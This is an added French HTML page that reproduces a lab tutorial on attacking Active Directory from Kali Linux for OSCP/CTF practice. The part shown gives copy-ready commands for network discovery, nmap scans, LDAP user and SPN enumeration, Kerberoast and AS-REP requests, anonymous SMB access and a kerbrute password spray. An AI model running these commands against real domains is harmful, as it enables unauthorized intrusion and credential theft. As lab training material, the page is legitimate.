@@ -1,0 +1,1625 @@
+<!doctype html><html lang="fr"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; base-uri 'none'; form-action 'none'"><title>Guide statique</title><link rel="stylesheet" href="/assets/guide.css"><link rel="stylesheet" href="/assets/cyberpunk.css"></head><body><nav><img class="guide-avatar" src="/branding/neon-monk.png" alt="OSCP"><a href="/">← Retour au dashboard Exam Safe</a></nav><main><h1>Active Directory · Guide V2</h1><body><div id="progress"></div><div id="scrim"></div>
+<aside><div><span>AD</span><div><strong>ACTIVE DIRECTORY</strong><p>THECyb0rg Lab · Document intégral</p></div></div><div>⌄   OUTLINE <div><button id="collapse">−</button><button id="expand">+</button></div></div><input id="nav-filter"/><nav id="nav"><a>Accueil et contexte</a><details><summary><span>Présentation</span><span>4</span></summary><div><a><span>0</span><span>Préparation Kali · export</span></a><a><span>01</span><span>Objectif et contexte du document</span></a><a><span>02</span><span>Structure générale du PDF</span></a><a><span>03</span><span>Outils utilisés dans le document</span></a><a><span>04</span><span>Workflow global de l’attaque</span></a></div></details><details><summary><span>Reconnaissance et découverte</span><span>11</span></summary><div><a><span>05</span><span>Reconnaissance</span></a><a><span>06</span><span>Identify Potential Targets</span></a><a><span>07</span><span>Scan du Domain Controller avec Nmap</span></a><a><span>08</span><span>LDAP avec Nmap</span></a><a><span>09</span><span>Unauthenticated Enumeration</span></a><a><span>10</span><span>Énumération des utilisateurs avec windapsearch</span></a><a><span>11</span><span>Énumération des groupes</span></a><a><span>12</span><span>Énumération des SPN</span></a><a><span>13</span><span>Vérification Kerberoasting avec Impacket</span></a><a><span>14</span><span>Vérification AS-REP Roasting avec Impacket</span></a><a><span>15</span><span>SMB Anonymous / Open Share</span></a></div></details><details><summary><span>Exploitation et accès initial</span><span>11</span></summary><div><a><span>16</span><span>Exploitation</span></a><a><span>17</span><span>Création d’une User List</span></a><a><span>18</span><span>Password Spray Attack</span></a><a><span>19</span><span>Password Spray via SMB</span></a><a><span>20</span><span>Password Spray via WinRM</span></a><a><span>21</span><span>Kerberoast Attack</span></a><a><span>22</span><span>Cracking du ticket Kerberoast</span></a><a><span>23</span><span>AS-REProast Attack</span></a><a><span>24</span><span>Cracking AS-REP avec John</span></a><a><span>25</span><span>Initial Access — Evil-WinRM-Py</span></a><a><span>26</span><span>Initial Access — Metasploit PsExec</span></a></div></details><details><summary><span>LDAP authentifié et BloodHound</span><span>5</span></summary><div><a><span>27</span><span>BloodHound and Authenticated Enumeration</span></a><a><span>28</span><span>Authenticated LDAP Enumeration — Computers</span></a><a><span>29</span><span>Unconstrained Delegation</span></a><a><span>30</span><span>BloodHound depuis Kali</span></a><a><span>31</span><span>BloodHound — informations collectées</span></a></div></details><details><summary><span>DCSync, Responder et identifiants</span><span>7</span></summary><div><a><span>32</span><span>Credential Harvest</span></a><a><span>33</span><span>DCSync Attack</span></a><a><span>34</span><span>Dump des hashes avec Impacket</span></a><a><span>35</span><span>Responder</span></a><a><span>36</span><span>Scénario Responder HTTP</span></a><a><span>37</span><span>Cracking NTLMv2</span></a><a><span>38</span><span>Scénario Responder SMB</span></a></div></details><details><summary><span>Mouvement latéral</span><span>4</span></summary><div><a><span>39</span><span>Lateral Movement</span></a><a><span>40</span><span>Pass-The-Hash Attack</span></a><a><span>41</span><span>PTH contre le Domain Controller</span></a><a><span>42</span><span>PowerShell Remoting</span></a></div></details><details><summary><span>Havoc et C2</span><span>7</span></summary><div><a><span>43</span><span>Havoc C2 Framework</span></a><a><span>44</span><span>Configuration Havoc</span></a><a><span>45</span><span>Client Havoc</span></a><a><span>46</span><span>Génération du payload Havoc</span></a><a><span>47</span><span>Hébergement du payload</span></a><a><span>48</span><span>Delivery du payload depuis une session PTH</span></a><a><span>49</span><span>Réplication vers PC1 et PC2</span></a></div></details><details><summary><span>Synthèse et annexes de référence</span><span>7</span></summary><div><a><span>50</span><span>Tableau synthétique des attaques</span></a><a><span>51</span><span>Ports importants dans le scénario AD</span></a><a><span>52</span><span>Commandes clés — cheat sheet</span></a><a><span>53</span><span>Checklist pratique</span></a><a><span>54</span><span>Points techniques importants du document</span></a><a><span>55</span><span>Incohérences / coquilles visibles dans le PDF</span></a><a><span>56</span><span>Résumé final</span></a></div></details></nav><div>56 sections · 106 blocs de code · Offline</div></aside>
+<div><header><button id="openmenu">☰</button><span>Cheat Sheets / <b>Active Directory / THECyb0rg</b></span><div><button id="searchbtn">⌕ <span>Rechercher</span> <kbd>Ctrl K</kbd></button><button id="fontminus">A−</button><button id="fontplus">A+</button><button id="print">▣</button></div></header>
+<div><section id="intro"><div>OFFENSIVE OPS · KALI LINUX · OSCP / HTB / CTF</div><h1>Attacking Active Directory<br/><span>THECyb0rg Lab</span></h1><p>Reproduction intégrale en HTML du résumé technique transmis : tableaux restructurés pour la lecture, commandes inchangées, workflow complet, errata et références du laboratoire. Le texte n’a pas été remplacé par un résumé abrégé.</p><div><span>56 sections d’origine</span><span>106 blocs techniques</span><span>Tableaux et checklists</span><span>100 % hors ligne</span></div><div><a>Reconnaissance</a><a>Kerberos / Spray</a><a>BloodHound</a><a>DCSync</a><a>Havoc</a><a>Errata</a></div></section><article><h1 id="resume-technique-attacking-active-directory-ad-environment-from-kali-linux">Résumé technique — Attacking Active Directory (AD) Environment from Kali Linux</h1>
+<blockquote>
+<p><strong>Source :</strong> <code>Attacking Active Directory (AD) from Kali Linux(1).pdf</code><br/>
+<strong>Auteur :</strong> Seang Y Phuon / THECyb0rg Lab<br/>
+<strong>Sujet :</strong> Offensive Ops — attaque d’un environnement Active Directory depuis Kali Linux<br/>
+<strong>Format :</strong> résumé technique structuré en tableaux, commandes et workflow<br/>
+<strong>Remarque importante :</strong> les commandes ci-dessous reprennent le contenu du PDF et son environnement de laboratoire. Certaines lignes du PDF contiennent des incohérences typographiques ; elles sont signalées au lieu d’être corrigées silencieusement.</p>
+</blockquote>
+<hr/>
+<div>Présentation</div><h3 id="preparation-variables-kali">Préparation rapide — Variables Kali (Bash)</h3><p>À exécuter sur Kali avant les commandes. <strong>$ip</strong> désigne le DC, tandis que $pc1 désigne une workstation distincte. Variables de laboratoire, à adapter au périmètre autorisé.</p><section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code><span># Valeurs du laboratoire THECyb0rg (remplacer selon ta cible autorisée)</span>
+<span>export</span><span> </span><span>ip</span><span>=</span><span>'192.168.192.142'</span><span> </span><span># DC / IP cible dans ce scénario</span>
+<span>export</span><span> </span><span>pc1</span><span>=</span><span>'192.168.192.139'</span><span> </span><span># Poste Windows PC1</span>
+<span>export</span><span> </span><span>lhost</span><span>=</span><span>'192.168.192.128'</span><span> </span><span># Kali / serveur HTTP</span>
+<span>export</span><span> </span><span>subnet</span><span>=</span><span>'192.168.192.0/24'</span><span> </span><span># Réseau de lab</span>
+<span>export</span><span> </span><span>iface</span><span>=</span><span>'eth0'</span><span> </span><span># Interface Kali : vérifier avec ip -br a</span>
+<span>export</span><span> </span><span>domain</span><span>=</span><span>'thecyborg.lab'</span><span> </span><span># Domaine AD</span>
+<span>export</span><span> </span><span>dchost</span><span>=</span><span>'thecyborg-ad.thecyborg.lab'</span><span> </span><span># Nom DNS du DC (à vérifier)</span>
+<span>export</span><span> </span><span>user</span><span>=</span><span>'user1'</span><span> </span><span># Compte de laboratoire</span>
+<span>export</span><span> </span><span>password</span><span>=</span><span>'Password@123'</span><span> </span><span># EXEMPLE de lab seulement</span>
+<span>export</span><span> </span><span>usersfile</span><span>=</span><span>'UserList.txt'</span><span> </span><span># Liste de comptes autorisés</span>
+<span>export</span><span> </span><span>wordlist</span><span>=</span><span>'/root/Desktop/AD-Lab/PasswordList.txt'</span>
+<span>export</span><span> </span><span>tgsfile</span><span>=</span><span>'kerbticket.txt'</span>
+<span>export</span><span> </span><span>asrepfile</span><span>=</span><span>'asrep.txt'</span>
+<span>export</span><span> </span><span>ntlmfile</span><span>=</span><span>'ntlmhashes.txt'</span>
+<span>export</span><span> </span><span>hashes</span><span>=</span><span>'LMHASH:NTHASH'</span><span> </span><span># Remplacer seulement pour un exercice autorisé</span>
+<span># Contrôles rapides</span>
+<span>printf</span><span> </span><span>'Cible=%s | Domaine=%s | Kali=%s\n'</span><span> </span><span>"</span><span>$ip</span><span>"</span><span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>"</span><span>$lhost</span><span>"</span>
+ip<span> </span>-br<span> </span>a<span>;</span><span> </span>ip<span> </span>route
+</code></pre></section><blockquote><p>Les variables Bash ne se développent pas automatiquement dans CMD, PowerShell ou msfconsole. Les adresses historiques y restent indiquées ; ne pas utiliser de secrets réels dans ces exports.</p></blockquote><h2 id="1-objectif-et-contexte-du-document">1. Objectif et contexte du document</h2>
+<p>Le document présente une chaîne d’attaque Active Directory menée <strong>depuis Kali Linux</strong>, en privilégiant des outils open source plutôt qu’une approche basée uniquement sur PowerShell depuis un poste Windows compromis.</p>
+<table>
+<thead>
+<tr>
+<th>Élément</th>
+<th>Détail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Environnement</td>
+<td>Active Directory Windows</td>
+</tr>
+<tr>
+<td>Machine d’attaque</td>
+<td>Kali Linux</td>
+</tr>
+<tr>
+<td>But</td>
+<td>Reconnaissance, exploitation, énumération AD, collecte de credentials, mouvement latéral et C2</td>
+</tr>
+<tr>
+<td>Type de lab</td>
+<td>Environnement volontairement vulnérable et contrôlé</td>
+</tr>
+<tr>
+<td>Approche</td>
+<td>Outils open source + techniques offensives classiques AD</td>
+</tr>
+<tr>
+<td>Limitation annoncée</td>
+<td>Le contournement des protections de sécurité n’est pas le sujet principal du document</td>
+</tr>
+<tr>
+<td>Usage</td>
+<td>Démonstration éducative en environnement autorisé</td>
+</tr>
+</tbody>
+</table>
+<p>Le document explique qu’un attaquant cherche généralement d’abord un <strong>foothold sur une machine jointe au domaine</strong>, puis utilise cet accès pour <strong>énumérer l’AD, attaquer le DC et se déplacer latéralement</strong>.</p>
+<hr/>
+<h2 id="2-structure-generale-du-pdf">2. Structure générale du PDF</h2>
+<table>
+<thead>
+<tr>
+<th>Section</th>
+<th>Sujet</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>Reconnaissance</td>
+</tr>
+<tr>
+<td>1.1</td>
+<td>Know Your <code>#SHELL</code></td>
+</tr>
+<tr>
+<td>1.2</td>
+<td>Identify Potential Targets</td>
+</tr>
+<tr>
+<td>1.3</td>
+<td>Unauthenticated Enumeration</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Exploitation</td>
+</tr>
+<tr>
+<td>2.1</td>
+<td>Password Spray Attack</td>
+</tr>
+<tr>
+<td>2.2</td>
+<td>Kerberoast Attack</td>
+</tr>
+<tr>
+<td>2.3</td>
+<td>AS-REProast Attack</td>
+</tr>
+<tr>
+<td>2.4</td>
+<td>Initial Access</td>
+</tr>
+<tr>
+<td>3</td>
+<td>BloodHound and Authenticated Enumeration</td>
+</tr>
+<tr>
+<td>3.1</td>
+<td>Authenticated LDAP Enumeration</td>
+</tr>
+<tr>
+<td>3.2</td>
+<td>Unleash Your BloodHound</td>
+</tr>
+<tr>
+<td>4</td>
+<td>Credential Harvest</td>
+</tr>
+<tr>
+<td>4.1</td>
+<td>DCSync Attack</td>
+</tr>
+<tr>
+<td>4.2</td>
+<td>Malicious Responder</td>
+</tr>
+<tr>
+<td>5</td>
+<td>Lateral Movement</td>
+</tr>
+<tr>
+<td>5.1</td>
+<td>Pass-The-Hash Attack</td>
+</tr>
+<tr>
+<td>5.1</td>
+<td>PowerShell Remoting</td>
+</tr>
+<tr>
+<td>6</td>
+<td>Havoc C2 Framework</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="3-outils-utilises-dans-le-document">3. Outils utilisés dans le document</h2>
+<table>
+<thead>
+<tr>
+<th>Outil</th>
+<th>Rôle</th>
+<th>Utilisation dans le PDF</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>ifconfig</code></td>
+<td>Réseau local Kali</td>
+<td>Identifier l’adresse IP et l’interface</td>
+</tr>
+<tr>
+<td><code>route -n</code></td>
+<td>Routage</td>
+<td>Identifier le subnet local</td>
+</tr>
+<tr>
+<td><code>nbtscan</code></td>
+<td>Découverte Windows/NetBIOS</td>
+<td>Identifier machines, IPs et hostnames</td>
+</tr>
+<tr>
+<td><code>nmap</code></td>
+<td>Scan réseau</td>
+<td>Ports, services, LDAP</td>
+</tr>
+<tr>
+<td><code>windapsearch.py</code></td>
+<td>LDAP / AD</td>
+<td>Users, groups, computers, SPN, délégation</td>
+</tr>
+<tr>
+<td><code>smbclient</code></td>
+<td>SMB</td>
+<td>Shares anonymes et accès aux partages</td>
+</tr>
+<tr>
+<td><code>kerbrute</code></td>
+<td>Kerberos</td>
+<td>Password spraying</td>
+</tr>
+<tr>
+<td>CrackMapExec</td>
+<td>Authentification / spraying</td>
+<td>SMB et WinRM</td>
+</tr>
+<tr>
+<td>Impacket <code>GetUserSPNs.py</code></td>
+<td>Kerberos</td>
+<td>Kerberoasting</td>
+</tr>
+<tr>
+<td>Impacket <code>GetNPUsers.py</code></td>
+<td>Kerberos</td>
+<td>AS-REP Roasting</td>
+</tr>
+<tr>
+<td><code>hashcat</code></td>
+<td>Cracking</td>
+<td>Tickets Kerberos TGS</td>
+</tr>
+<tr>
+<td>John the Ripper</td>
+<td>Cracking</td>
+<td>AS-REP et NTLMv2</td>
+</tr>
+<tr>
+<td>Evil-WinRM-Py</td>
+<td>WinRM</td>
+<td>Accès initial distant</td>
+</tr>
+<tr>
+<td>Metasploit</td>
+<td>Exploitation</td>
+<td><code>windows/smb/psexec</code></td>
+</tr>
+<tr>
+<td><code>bloodhound-python</code></td>
+<td>AD graph collection</td>
+<td>Extraction d’objets AD</td>
+</tr>
+<tr>
+<td>Neo4j</td>
+<td>Base de données graph</td>
+<td>Backend BloodHound</td>
+</tr>
+<tr>
+<td>BloodHound</td>
+<td>Analyse AD</td>
+<td>Visualisation des chemins d’attaque</td>
+</tr>
+<tr>
+<td>Impacket <code>secretsdump</code></td>
+<td>Credential dumping</td>
+<td>Extraction de hashes depuis le DC</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>Poisoning / rogue auth</td>
+<td>Capture NTLMv2</td>
+</tr>
+<tr>
+<td>Impacket <code>psexec.py</code></td>
+<td>Remote execution</td>
+<td>Pass-the-Hash et accès distant</td>
+</tr>
+<tr>
+<td>PowerShell Remoting</td>
+<td>Mouvement latéral</td>
+<td><code>Enter-PSSession</code></td>
+</tr>
+<tr>
+<td>Havoc C2</td>
+<td>Command &amp; Control</td>
+<td>Gestion de sessions compromises</td>
+</tr>
+<tr>
+<td><code>python -m http.server</code></td>
+<td>Serveur HTTP</td>
+<td>Héberger payload C2</td>
+</tr>
+<tr>
+<td><code>certutil.exe</code></td>
+<td>Download Windows</td>
+<td>Télécharger un payload depuis Kali</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="4-workflow-global-de-l-attaque">4. Workflow global de l’attaque</h2>
+<span id="cmd-1561"></span><div>CMD-1561 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Reconnaissance
+   ↓
+Découverte des machines
+   ↓
+Scan du Domain Controller
+   ↓
+Énumération LDAP non authentifiée
+   ↓
+Users / Groups / SPN / AS-REP candidates / Shares
+   ↓
+Password Spray
+   ↓
+Kerberoasting / AS-REP Roasting
+   ↓
+Cracking
+   ↓
+Initial Access
+   ↓
+Authenticated LDAP Enumeration
+   ↓
+BloodHound
+   ↓
+Credential Harvest
+   ↓
+DCSync / Responder
+   ↓
+Pass-The-Hash
+   ↓
+PowerShell Remoting
+   ↓
+Havoc C2
+</code></pre></section><hr/>
+<div>Reconnaissance et découverte</div><h2 id="5-reconnaissance">5. Reconnaissance</h2>
+<h3 id="5-1-know-your-shell">5.1 Know Your <code>#SHELL</code></h3>
+<p>Le document commence par identifier l’adresse IP de Kali et la topologie réseau locale.</p>
+<span id="cmd-1562"></span><div>CMD-1562 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>ifconfig
+route<span> </span>-n
+</code></pre></section><table>
+<thead>
+<tr>
+<th>Commande</th>
+<th>Objectif</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>ifconfig</code></td>
+<td>Voir IP, interface et masque</td>
+</tr>
+<tr>
+<td><code>route -n</code></td>
+<td>Voir routes et subnet accessible</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="6-identify-potential-targets">6. Identify Potential Targets</h2>
+<h3 id="6-1-decouverte-netbios">6.1 Découverte NetBIOS</h3>
+<span id="cmd-1563"></span><div>CMD-1563 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nbtscan<span> </span>-r<span> </span><span>"</span><span>$subnet</span><span>"</span>
+</code></pre></section><p>Objectif :</p>
+<table>
+<thead>
+<tr>
+<th>Information</th>
+<th>Utilité</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>IP</td>
+<td>Identifier les machines</td>
+</tr>
+<tr>
+<td>Hostname</td>
+<td>Reconnaître le rôle potentiel</td>
+</tr>
+<tr>
+<td>MAC</td>
+<td>Identifier l’hôte</td>
+</tr>
+<tr>
+<td>NetBIOS name</td>
+<td>Repérer Windows/DC/workstations</td>
+</tr>
+</tbody>
+</table>
+<p>Le screenshot du document montre plusieurs systèmes Windows, dont un contrôleur de domaine et plusieurs postes.</p>
+<hr/>
+<h2 id="7-scan-du-domain-controller-avec-nmap">7. Scan du Domain Controller avec Nmap</h2>
+<h3 id="7-1-tous-les-ports">7.1 Tous les ports</h3>
+<span id="cmd-1564"></span><div>CMD-1564 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nmap<span> </span>-p-<span> </span>--min-rate<span>=</span><span>10000</span><span> </span>-Pn<span> </span><span>$ip</span><span> </span>-n
+</code></pre></section><table>
+<thead>
+<tr>
+<th>Option</th>
+<th>Rôle</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>-p-</code></td>
+<td>Tous les ports TCP</td>
+</tr>
+<tr>
+<td><code>--min-rate=10000</code></td>
+<td>Accélérer le scan</td>
+</tr>
+<tr>
+<td><code>-Pn</code></td>
+<td>Ne pas faire de host discovery</td>
+</tr>
+<tr>
+<td><code>-n</code></td>
+<td>Pas de résolution DNS</td>
+</tr>
+</tbody>
+</table>
+<p>Le PDF montre notamment les services classiques AD ouverts sur le DC :</p>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>53</td>
+<td>DNS</td>
+</tr>
+<tr>
+<td>88</td>
+<td>Kerberos</td>
+</tr>
+<tr>
+<td>135</td>
+<td>MSRPC</td>
+</tr>
+<tr>
+<td>139</td>
+<td>NetBIOS-SSN</td>
+</tr>
+<tr>
+<td>389</td>
+<td>LDAP</td>
+</tr>
+<tr>
+<td>445</td>
+<td>SMB</td>
+</tr>
+<tr>
+<td>464</td>
+<td>Kerberos password change</td>
+</tr>
+<tr>
+<td>593</td>
+<td>RPC over HTTP</td>
+</tr>
+<tr>
+<td>636</td>
+<td>LDAPS</td>
+</tr>
+<tr>
+<td>3268</td>
+<td>Global Catalog LDAP</td>
+</tr>
+<tr>
+<td>3269</td>
+<td>Global Catalog LDAPS</td>
+</tr>
+<tr>
+<td>3389</td>
+<td>RDP</td>
+</tr>
+<tr>
+<td>5985</td>
+<td>WinRM</td>
+</tr>
+<tr>
+<td>9389</td>
+<td>Active Directory Web Services</td>
+</tr>
+<tr>
+<td>47001</td>
+<td>WinRM / HTTP service</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="8-ldap-avec-nmap">8. LDAP avec Nmap</h2>
+<p>Le document utilise un script LDAP Nmap pour récupérer des informations supplémentaires sur le domaine.</p>
+<span id="cmd-1565"></span><div>CMD-1565 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nmap<span> </span>-sV<span> </span><span>$ip</span><span> </span>-n<span> </span>-p389,636<span> </span>--script<span> </span>ldap-search.nse<span> </span>-Pn
+</code></pre></section><blockquote>
+<p>Le PDF montre visuellement des informations comme le naming context / domaine LDAP.</p>
+</blockquote>
+<table>
+<thead>
+<tr>
+<th>Élément recherché</th>
+<th>Exemple de valeur visible dans le lab</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Domaine</td>
+<td><code>thecyborg.lab</code></td>
+</tr>
+<tr>
+<td>DC</td>
+<td>Contrôleur de domaine du lab</td>
+</tr>
+<tr>
+<td>LDAP</td>
+<td>Ports 389/636</td>
+</tr>
+<tr>
+<td>Base DN</td>
+<td><code>DC=thecyborg,DC=lab</code></td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="9-unauthenticated-enumeration">9. Unauthenticated Enumeration</h2>
+<p>Le document montre qu’une quantité importante d’informations AD peut être extraite <strong>sans credentials</strong> lorsque la configuration le permet.</p>
+<hr/>
+<h2 id="10-enumeration-des-utilisateurs-avec-windapsearch">10. Énumération des utilisateurs avec windapsearch</h2>
+<p>Commande :</p>
+<span id="cmd-1566"></span><div>CMD-1566 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span>--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span>-U<span> </span>--full<span> </span><span>|</span><span> </span>grep<span> </span>sAMAccountName
+</code></pre></section><p>Objectif :</p>
+<table>
+<thead>
+<tr>
+<th>Attribut</th>
+<th>Utilité</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>sAMAccountName</code></td>
+<td>Nom de compte AD</td>
+</tr>
+<tr>
+<td><code>description</code></td>
+<td>Peut contenir des notes sensibles</td>
+</tr>
+<tr>
+<td><code>userAccountControl</code></td>
+<td>État / configuration du compte</td>
+</tr>
+</tbody>
+</table>
+<p>Le document montre un cas où un <strong>mot de passe a été placé dans l’attribut <code>description</code> d’un utilisateur</strong>, ce qui constitue une mauvaise pratique d’administration.</p>
+<p>Pour chercher user + description :</p>
+<span id="cmd-1567"></span><div>CMD-1567 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span>--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span>-U<span> </span>--full<span> </span><span>|</span><span> </span><span>\</span>
+grep<span> </span>-iE<span> </span><span>"sAMAccountName | description"</span>
+</code></pre></section><hr/>
+<h2 id="11-enumeration-des-groupes">11. Énumération des groupes</h2>
+<span id="cmd-1568"></span><div>CMD-1568 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span>--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span>-G<span> </span><span>|</span><span> </span>grep<span> </span>cn
+</code></pre></section><p>Le document montre notamment des groupes AD comme :</p>
+<span id="cmd-1569"></span><div>CMD-1569 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Domain Admins
+Domain Users
+Domain Computers
+Enterprise Admins
+Administrators
+Remote Management
+IT Helpdesk
+Sales
+Production Users
+</code></pre></section><p>Objectif : identifier les groupes à privilèges et les groupes métiers pouvant orienter l’attaque.</p>
+<hr/>
+<h2 id="12-enumeration-des-spn">12. Énumération des SPN</h2>
+<p>Le but est de trouver les comptes disposant d’un <strong>Service Principal Name</strong> potentiellement exploitables via Kerberoasting.</p>
+<p>Commande montrée :</p>
+<span id="cmd-1570"></span><div>CMD-1570 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span>--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span>--user-spns
+</code></pre></section><blockquote>
+<p><strong>Note :</strong> le PDF utilise ici <code>192.198.192.142</code>, alors que le reste du lab utilise <code>192.168.192.142</code>. Il s’agit vraisemblablement d’une incohérence typographique du document.</p>
+</blockquote>
+<p>Le screenshot montre un compte du type :</p>
+<span id="cmd-1571"></span><div>CMD-1571 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>mssql_svc
+</code></pre></section><p>avec un SPN MSSQL.</p>
+<hr/>
+<h2 id="13-verification-kerberoasting-avec-impacket">13. Vérification Kerberoasting avec Impacket</h2>
+<p>Commande du PDF :</p>
+<span id="cmd-1572"></span><div>CMD-1572 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetUserSPNs.py<span> </span>-request<span> </span><span>"</span><span>$domain</span><span>"</span>
+</code></pre></section><p>But : récupérer les comptes de service associés à des SPN.</p>
+<hr/>
+<h2 id="14-verification-as-rep-roasting-avec-impacket">14. Vérification AS-REP Roasting avec Impacket</h2>
+<span id="cmd-1573"></span><div>CMD-1573 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetNPUsers.py<span> </span>-request<span> </span><span>"</span><span>$domain</span><span>/"</span><span> </span>-dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span>
+</code></pre></section><p>But : identifier les utilisateurs dont la préauthentification Kerberos n’est pas requise.</p>
+<hr/>
+<h2 id="15-smb-anonymous-open-share">15. SMB Anonymous / Open Share</h2>
+<p>Lister les shares :</p>
+<span id="cmd-1574"></span><div>CMD-1574 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>smbclient<span> </span>-L<span> </span><span>"//</span><span>$ip</span><span>"</span><span> </span>-N
+</code></pre></section><p>Accéder au share <code>Common</code> :</p>
+<span id="cmd-1575"></span><div>CMD-1575 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>smbclient<span> </span><span>"//</span><span>$ip</span><span>/Common"</span><span> </span>-N
+</code></pre></section><p>Dans le lab, le document montre un partage <code>Common</code> accessible sans authentification.</p>
+<table>
+<thead>
+<tr>
+<th>Vérification</th>
+<th>Pourquoi</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Shares anonymes</td>
+<td>Fuite de fichiers</td>
+</tr>
+<tr>
+<td>Scripts</td>
+<td>Credentials / configuration</td>
+</tr>
+<tr>
+<td>Documents</td>
+<td>Informations utilisateurs</td>
+</tr>
+<tr>
+<td>Fichiers <code>.ps1</code></td>
+<td>Potentiels secrets / scripts d’administration</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<div>Exploitation et accès initial</div><h2 id="16-exploitation">16. Exploitation</h2>
+<p>Le document passe ensuite de l’énumération à l’exploitation des mauvaises configurations découvertes.</p>
+<hr/>
+<h2 id="17-creation-d-une-user-list">17. Création d’une User List</h2><blockquote><p>Vérifier que le fichier utilisateur ne contient que les noms de comptes et non les préfixes LDAP ; la sortie du grep historique peut nécessiter un nettoyage.</p></blockquote>
+<p>Commande :</p>
+<span id="cmd-1576"></span><div>CMD-1576 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span>--dc-ip<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span>-U<span> </span>--full<span> </span><span>|</span><span> </span><span>\</span>
+grep<span> </span>-iE<span> </span><span>"sAMAccountName"</span><span> </span><span>|</span><span> </span>tee<span> </span><span>"</span><span>$usersfile</span><span>"</span>
+</code></pre></section><p>But :</p>
+<span id="cmd-1577"></span><div>CMD-1577 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>AD enumeration
+   ↓
+Userlist.txt
+   ↓
+Password spray
+</code></pre></section><hr/>
+<h2 id="18-password-spray-attack">18. Password Spray Attack</h2>
+<h3 id="18-1-kerberos-avec-kerbrute">18.1 Kerberos avec Kerbrute</h3>
+<span id="cmd-1578"></span><div>CMD-1578 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./kerbrute<span> </span>passwordspray<span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+<span>"</span><span>$usersfile</span><span>"</span><span> </span><span>\</span>
+<span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+--dc<span> </span><span>"</span><span>$ip</span><span>"</span>
+</code></pre></section><p>But : tester <strong>un mot de passe commun contre plusieurs comptes</strong>, plutôt que de tester une grande liste de mots de passe contre un seul compte.</p>
+<hr/>
